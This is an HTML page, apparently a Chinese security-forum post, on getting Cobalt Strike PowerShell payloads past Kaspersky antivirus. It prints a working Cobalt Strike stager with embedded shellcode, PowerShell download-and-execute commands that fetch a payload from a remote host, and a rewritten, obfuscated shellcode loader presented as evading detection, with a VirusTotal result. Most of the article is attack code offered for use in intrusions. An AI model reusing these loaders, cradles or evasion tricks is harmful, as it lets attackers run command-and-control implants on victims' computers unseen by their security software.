@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>CobaltStrike Powershell Bypass AV 初探</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>CobaltStrike Powershell Bypass AV 初探</h1>
+
+<div class="meta">
+
+作者：Rabbittb
+
+<br>
+
+发布时间：2020-04-03 21:14:40
+
+<br>
+
+浏览：14762
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">CobaltStrike Powershell Bypass AV 初探</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-04-03 21:14:40</span>
+<span class="meta_comments"><a href="articles-55754.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-8251.html" title="Rabbittb" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Rabbittb</a></span>
+                        <span class="meta_eyes">14762</span>
+                        <span class="meta_thumbs_up">9</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h3>0x01 Payload 分析</h3>
+<p><code>CobaltStrike</code> 版本不同所生成的<code>payload</code> 的也是不同的，方式大同小异，本文基于以下版本生成的 <code>payload</code> 进行分析。</p>
+<p>Version : CobaltStrike 3.8 May 23,2017</p>
+<p>Version : CobaltStrike 3.14 May 4,2019</p>
+<p>CobaltStrike 提供了两种执行 payload 的方式：</p>
+<ul>
+<li>远程加载payload <code>powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('URL'))"</code></li>
+<li>执行编码后的payload <code>powershell -nop -w hidden -encodedcommand base64code</code></li>
+</ul>
+<p>执行的 payload 如下</p>
+<pre><code>$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String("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"));IEX (New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd();</code></pre>
+<p>内容用 <code>Gzip</code> 压缩过，首先需要解压缩，可以使用以下几种方式来处理：</p>
+<pre><code class="language-python">import base64
+import gzip
+text = "...."
+print(gzip.decompress(base64.b64decode(text)).decode())</code></pre>
+<pre><code class="language-php">php -r 'echo gzdecode(base64_decode("...."));'</code></pre>
+<p>或者修改 <code>payload</code> 让他直接输出不执行：</p>
+<pre><code>$s=New-Object IO.MemoryStream(,[Convert]::FromBase64String("...."));$a =New-Object 
+IO.StreamReader(New-Object IO.Compression.GzipStream($s,
+[IO.Compression.CompressionMode]::Decompress));$a.ReadToEnd()</code></pre>
+<p>处理后的代码如下所示：</p>
+<pre><code>Set-StrictMode -Version 2
+
+$DoIt = @'
+function func_get_proc_address {
+    Param ($var_module, $var_procedure)       
+    $var_unsafe_native_methods = ([AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -And $_.Location.Split('\\')[-1].Equals('System.dll') }).GetType('Microsoft.Win32.UnsafeNativeMethods')
+
+    return $var_unsafe_native_methods.GetMethod('GetProcAddress').Invoke($null, @([System.Runtime.InteropServices.HandleRef](New-Object System.Runtime.InteropServices.HandleRef((New-Object IntPtr), ($var_unsafe_native_methods.GetMethod('GetModuleHandle')).Invoke($null, @($var_module)))), $var_procedure))
+}
+
+function func_get_delegate_type {
+    Param (
+       [Parameter(Position = 0, Mandatory = $True)] [Type[]] $var_parameters,
+       [Parameter(Position = 1)] [Type] $var_return_type = [Void]
+    )
+
+    $var_type_builder = [AppDomain]::CurrentDomain.DefineDynamicAssembly((New-Object System.Reflection.AssemblyName('ReflectedDelegate')), [System.Reflection.Emit.AssemblyBuilderAccess]::Run).DefineDynamicModule('InMemoryModule', $false).DefineType('MyDelegateType', 'Class, Public, Sealed, AnsiClass, AutoClass', [System.MulticastDelegate])
+    $var_type_builder.DefineConstructor('RTSpecialName, HideBySig, Public', [System.Reflection.CallingConventions]::Standard, $var_parameters).SetImplementationFlags('Runtime, Managed')
+    $var_type_builder.DefineMethod('Invoke', 'Public, HideBySig, NewSlot, Virtual', $var_return_type, $var_parameters).SetImplementationFlags('Runtime, Managed')
+
+    return $var_type_builder.CreateType()
+}
+
+[Byte[]]$var_code = [System.Convert]::FromBase64String("/OiJAAAAYInlMdJki1Iwi1IMi1IUi3IoD7dKJjH/McCsPGF8Aiwgwc8NAcfi8FJXi1IQi0I8AdCLQHiFwHRKAdBQi0gYi1ggAdPjPEmLNIsB1jH/McCswc8NAcc44HX0A334O30kdeJYi1gkAdNmiwxLi1gcAdOLBIsB0IlEJCRbW2FZWlH/4FhfWosS64ZdaG5ldABod2luaVRoTHcmB//V6IAAAABNb3ppbGxhLzQuMCAoY29tcGF0aWJsZTsgTVNJRSA4LjA7IFdpbmRvd3MgTlQgNi4xKQBYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYAFkx/1dXV1dRaDpWeaf/1et5WzHJUVFqA1FRaCVbAABTUGhXiZ/G/9XrYlkx0lJoAAJghFJSUlFSUGjrVS47/9WJxjH/V1dXV1ZoLQYYe//VhcB0RDH/hfZ0BIn56wloqsXiXf/VicFoRSFeMf/VMf9XagdRVlBot1fgC//VvwAvAAA5x3S8Mf/rFetJ6Jn///8vaWlIQgAAaPC1olb/1WpAaAAQAABoAABAAFdoWKRT5f/Vk1NTiedXaAAgAABTVmgSloni/9WFwHTNiwcBw4XAdeVYw+g3////MTkyLjE2OC4xMjQuNAA=")
+
+$var_buffer = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((func_get_proc_address kernel32.dll VirtualAlloc), (func_get_delegate_type @([IntPtr], [UInt32], [UInt32], [UInt32]) ([IntPtr]))).Invoke([IntPtr]::Zero, $var_code.Length,0x3000, 0x40)
+[System.Runtime.InteropServices.Marshal]::Copy($var_code, 0, $var_buffer, $var_code.length)
+
+$var_hthread = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((func_get_proc_address kernel32.dll CreateThread), (func_get_delegate_type @([IntPtr], [UInt32], [IntPtr], [IntPtr], [UInt32], [IntPtr]) ([IntPtr]))).Invoke([IntPtr]::Zero,0,$var_buffer,[IntPtr]::Zero,0,[IntPtr]::Zero)
+[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((func_get_proc_address kernel32.dll WaitForSingleObject), (func_get_delegate_type @([IntPtr], [Int32]))).Invoke($var_hthread,0xffffffff) | Out-Null
+'@
+
+If ([IntPtr]::size -eq 8) {
+    start-job { param($a) IEX $a } -RunAs32 -Argument $DoIt | wait-job | Receive-Job
+}
+else {
+    IEX $DoIt
+}</code></pre>
+<p>展开后其实是一个 <code>shellcodeloader</code> ， <code>func_get_proc_address</code>  用于获取函数地址， <code>func_get_delegate_type</code> 用于返回委托类型，然后再用<code>GetDelegateForFunctionPointer</code> 将函数指针转换为委托再进行调用，而中间那一串 <code>base64</code> 代码其实就是最终执行的 <code>shellcode</code>。接下来就是申请内存、创建线程、执行 <code>shellcode</code>。稍微更改一下就是一个通用的 <code>shellcodeloader</code>。</p>
+<h3>0x02 Bypass AV</h3>
+<p>在平常的渗透过程中，卡巴斯基的检测是最为严格的，这里选取卡巴斯基作为 Bypass 对象。</p>
+<p>以远程加载payload的方式为例，在命令上，需要修改下载字符串的语句</p>
+<pre><code>powershell.exe -nop -w hidden -c "IEX ((new-object net.webclient).downloadstring('http://192.168.90.153:8000/a'))"</code></pre>
+<p>方式很多，我这里直接用加密的方式绕过去，这样就可以正常访问到网页文件，并加载到内存中执行</p>
+<pre><code>powershell -nop -w hidden -c "[System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String('JGE9KChuZXctb2JqZWN0IG5ldC53ZWJjbGllbnQpLmRvd25sb2Fkc3RyaW5nKCJodHRwOi8vMTkyLjE2OC45MC4xNTM6ODAwMC9hIikpO0lFWCgkYSk='))|IEX";</code></pre>
+<p>光这一点是不够的，因为卡巴斯基对于请求页面中的信息也有检测（当前请求页面中的内容即为未解压缩的代码），经过反复尝试后，发现检查的对象是 <code>[Convert]::FromBase64String("...")</code>, 如果发现此函数，就对函数中的加密字符串进行解码，匹配是否含有恶意代码。这里提供两种绕过方式：</p>
+<ul>
+<li>
+<p>分割字符串</p>
+<p>举个例子：<code>[Convert]::FromBase64String("d2hvYW1p")</code> =&gt;<code>[Convert]::FromBase64String("d2h"+"vYW1p")</code></p>
+</li>
+<li>
+<p>不使用 <code>FromBase64String</code> </p>
+<p>我这里用反射来调用 <code>FromBase64String</code> ，当然你也可以自定义你的加密方式。</p>
+<p><code>[convert].GetMethod("FromBase64String",[type[]]@('string')).Invoke($null, “....”)</code></p>
+<p>修改后的代码为:</p>
+<pre><code>$s=New-Object IO.MemoryStream(,[convert].GetMethod("FromBase64String",[type[]]@('string')).Invoke($null,"........."));IEX (New-Object IO.StreamReader(New-Object IO.Compression.GzipStream($s,[IO.Compression.CompressionMode]::Decompress))).ReadToEnd();</code></pre>
+<p>修改后的文件可以直接使用 <code>CobaltStrike</code> -&gt; <code>Attacks</code> -&gt; <code>Web Drive-by</code> -&gt; <code>Host File</code> 来发布，然后使用远程加载payload直接执行，可以看到，无论哪一种修改方式都正常上线。到此初步绕过了卡巴斯基的查杀。</p>
+</li>
+</ul>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/2004032113529aeabffaeba5fa.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/2004032113529aeabffaeba5fa.png" class="size-full visible animated" width="480px"></a></div>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20040321139fa2b16ae7922cb6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20040321139fa2b16ae7922cb6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>一开始的时候，我使用的是 <code>CobaltStrike 3.8 May 23,2017</code> 来做的测试，测试过程中发现了一个奇怪的现象，修改后确实正常上线了，但是一段时间后卡巴斯基会检测到处于内存中的恶意代码，没办法，只能进一步分析。解压后，把 <code>shellcodeloader</code> 展开, 一步一步分析。最后发现在创建线程的时候，卡巴斯基格外敏感。</p>
+<pre><code>[System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((func_get_proc_address kernel32.dll CreateThread), (func_get_delegate_type @([IntPtr], [UInt32], [IntPtr], [IntPtr], [UInt32], [IntPtr]) ([IntPtr]))).Invoke([IntPtr]::Zero,0,$var_buffer,[IntPtr]::Zero,0,[IntPtr]::Zero)</code></pre>
+<p>无论你的 <code>shellcode</code> 如何变化，总是要解密放到内存里的，一旦创建线程，卡巴斯基就会对其进行检测，导致检测到恶意代码。没办法，不会修改<code>shellcode</code>，只能去看看有没有其他的调用方式，最后找到了这个 &lt;<a href="https://github.com/prnd432/MMFml/blob/master/mmfml.ps1" target="_blank">https://github.com/prnd432/MMFml/blob/master/mmfml.ps1</a>&gt;  他是通过<code>GetDelegateForFunctionPointer</code>来调用的，这种调用方式不会另外启动一个线程。修改调用方式后，成功绕过。尴尬的是，后来我发现先高版本的  <code>CobaltStrike 3.14 May 4,2019</code>  已经把 <code>shellcode</code> 的调用方式改成了用 <code>GetDelegateForFunctionPointer</code> 来调用.....</p>
+<h3>0x03 ShellCodeLoader &amp;&amp; Powershell Command</h3>
+<p>之后的工作就很简单了，因为 <code>payload</code> 本身就是一个 <code>shellcodeloader</code>，只需要稍微一下他的特征就可以达到免杀的效果，当然 <code>func_get_proc_address</code> <code>func_get_delegate_type</code> 中的特征也需要稍作变化，直接来看代码吧！</p>
+<pre><code>Set-StrictMode -Version 2
+
+function fuc {
+    return [System.Text.Encoding]::ASCII.GetString([convert].GetMethod("FromBase64String",[type[]]@('string')).Invoke($null,$args[0]));
+}
+function fuc1 {
+    $var_unsafe_native_methods = ([AppDomain]::CurrentDomain.GetAssemblies() | Where-Object { $_.GlobalAssemblyCache -And $_.Location.Split('\\')[-1].Equals('System.dll') }).GetType('Microsoft.Win32.UnsafeNativeMethods')
+    return $var_unsafe_native_methods.GetMethod('GetProcAddress').Invoke($null, @([System.Runtime.InteropServices.HandleRef](New-Object System.Runtime.InteropServices.HandleRef((New-Object IntPtr), ($var_unsafe_native_methods.GetMethod('GetModuleHandle')).Invoke($null, @("kernel32.dll")))), "VirtualAlloc"))
+}
+function fuc2 {
+    Param (
+       [Parameter(Position = 0, Mandatory = $True)] [Type[]] $var_parameters,
+       [Parameter(Position = 1)] [Type] $var_return_type = [Void]
+    )
+    $text = fuc JHZhcl90eXBlX2J1aWxkZXIgPSBbQXBwRG9tYWluXTo6Q3VycmVudERvbWFpbi5EZWZpbmVEeW5hbWljQXNzZW1ibHkoKE5ldy1PYmplY3QgU3lzdGVtLlJlZmxlY3Rpb24uQXNzZW1ibHlOYW1lKCdSZWZsZWN0ZWREZWxlZ2F0ZScpKSwgW1N5c3RlbS5SZWZsZWN0aW9uLkVtaXQuQXNzZW1ibHlCdWlsZGVyQWNjZXNzXTo6UnVuKS5EZWZpbmVEeW5hbWljTW9kdWxlKCdJbk1lbW9yeU1vZHVsZScsICRmYWxzZSkuRGVmaW5lVHlwZSgnTXlEZWxlZ2F0ZVR5cGUnLCAnQ2xhc3MsIFB1YmxpYywgU2VhbGVkLCBBbnNpQ2xhc3MsIEF1dG9DbGFzcycsIFtTeXN0ZW0uTXVsdGljYXN0RGVsZWdhdGVdKQoJJHZhcl90eXBlX2J1aWxkZXIuRGVmaW5lQ29uc3RydWN0b3IoJ1JUU3BlY2lhbE5hbWUsIEhpZGVCeVNpZywgUHVibGljJywgW1N5c3RlbS5SZWZsZWN0aW9uLkNhbGxpbmdDb252ZW50aW9uc106OlN0YW5kYXJkLCAkdmFyX3BhcmFtZXRlcnMpLlNldEltcGxlbWVudGF0aW9uRmxhZ3MoJ1J1bnRpbWUsIE1hbmFnZWQnKQoJJHZhcl90eXBlX2J1aWxkZXIuRGVmaW5lTWV0aG9kKCdJbnZva2UnLCAnUHVibGljLCBIaWRlQnlTaWcsIE5ld1Nsb3QsIFZpcnR1YWwnLCAkdmFyX3JldHVybl90eXBlLCAkdmFyX3BhcmFtZXRlcnMpLlNldEltcGxlbWVudGF0aW9uRmxhZ3MoJ1J1bnRpbWUsIE1hbmFnZWQnKQ==
+    IEX($text)
+    return $var_type_builder.CreateType()
+}
+If ([IntPtr]::size -eq 8) {
+
+    $str = fuc XXXXXXXXXXX# base64 两次后的 shellcode,直接用 cs 生成 raw 编码后即可
+    [Byte[]]$var_code = [convert].GetMethod("FromBase64String",[type[]]@('string')).Invoke($null,$str) 
+    $var_buffer = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer((fuc1 ), (fuc2 @([IntPtr], [UInt32], [UInt32], [UInt32]) ([IntPtr]))).Invoke([IntPtr]::Zero, $var_code.Length,0x3000, 0x40);
+    [System.Runtime.InteropServices.Marshal]::Copy($var_code, 0, $var_buffer, $var_code.length);
+    $var_runme = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer($var_buffer, (fuc2 @([IntPtr]) ([Void]))).Invoke([IntPtr]::Zero);
+}
+else {
+    IEX $DoIt
+}</code></pre>
+<p>为了方便，我把 <code>shellcode</code> 写死在里面了，如果你需要从外部获取，只需要稍微改一下就可以， V站查杀结果如下：</p>
+<p>&lt;<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.virustotal.com%2Fgui%2Ffile%2F626a3c5f04e305d28e40e08d813a52828910e4a11d8866cb1ef182eb7b751b22%2Fdetection" target="_blank">https://www.virustotal.com/gui/file/626a3c5f04e305d28e40e08d813a52828910e4a11d8866cb1ef182eb7b751b22/detection</a>&gt;
+</p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2004/20040321134a493524dda1d3e8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2004/20040321134a493524dda1d3e8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>不出网的情况，可以上传文件，然后 <code>powershell -nop -w hidden -c  "cat payload.txt|IEX"</code>，当然，也可以使用不落地的方式执行(压缩后再编码，以免过长)，方式如下</p>
+<pre><code>powershell -nop -w hidden -c "[System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String('....'))|IEX";</code></pre>
+<h3>参考链接</h3>
+<blockquote>
+<p><a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fwww.offensiveops.io%2Ftools%2Fcobalt-strike-bypassing-windows-defender-with-obfuscation%2F" target="_blank">http://www.offensiveops.io/tools/cobalt-strike-bypassing-windows-defender-with-obfuscation/</a></p>
+</blockquote>
+<blockquote>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsysopfb.github.io%2Fmalware%2C%2Freverse-engineering%2F2018%2F10%2F08%2FBeacon-in-a-jquery.html" target="_blank">https://sysopfb.github.io/malware,/reverse-engineering/2018/10/08/Beacon-in-a-jquery.html</a></p>
+</blockquote>
+<blockquote>
+<p><a href="https://github.com/prnd432/MMFml/blob/master/mmfml.ps1" target="_blank">https://github.com/prnd432/MMFml/blob/master/mmfml.ps1</a></p>
+</blockquote>
+<blockquote>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.cnblogs.com%2Fwj%2Farchive%2F2008%2F02%2F10%2F1066585.html" target="_blank">https://www.cnblogs.com/wj/archive/2008/02/10/1066585.html</a></p>
+</blockquote>
+<blockquote>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fevi1.cn%2Fpost%2Fpowershell-bypass-4%2F" target="_blank">https://evi1.cn/post/powershell-bypass-4/</a></p>
+</blockquote>
+<blockquote>
+<p><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdocs.microsoft.com%2Fzh-cn%2Fdotnet%2Fapi%2Fsystem.runtime.interopservices.marshal.getdelegateforfunctionpointer%3Fview%3Dnetframework-4.8%23System_Runtime_InteropServices_Marshal_GetDelegateForFunctionPointer__1_System_IntPtr_" target="_blank">https://docs.microsoft.com/zh-cn/dotnet/api/system.runtime.interopservices.marshal.getdelegateforfunctionpointer?view=netframework-4.8#System_Runtime_InteropServices_Marshal_GetDelegateForFunctionPointer__1_System_IntPtr_</a></p>
+</blockquote></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-8251.html"><span>Rabbittb</span></a><span class="posts">33篇文章</span><span class="posts">761篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
